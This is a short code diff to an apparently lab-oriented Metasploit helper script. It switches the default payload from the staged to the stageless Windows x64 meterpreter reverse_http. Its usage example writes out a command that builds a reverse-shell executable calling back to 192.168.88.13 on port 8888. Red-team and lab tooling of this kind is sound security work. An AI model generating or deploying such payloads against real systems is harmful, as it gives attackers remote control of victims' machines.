@@ -10,7 +10,7 @@ Example (matching the lab setup):
 
     plugin/metasploit/agent_compile.py \
         --root . \
-        --payload windows/x64/meterpreter/reverse_http \
+        --payload windows/x64/meterpreter_reverse_http \
         --lhost 192.168.88.13 --lport 8888 \
         --format exe --out tmp/msf_http_8888.exe
 
@@ -28,7 +28,7 @@ import subprocess
 import sys
 from pathlib import Path
 
-DEFAULT_PAYLOAD = "windows/x64/meterpreter/reverse_http"
+DEFAULT_PAYLOAD = "windows/x64/meterpreter_reverse_http"
 DEFAULT_FORMAT = "exe"
 
 
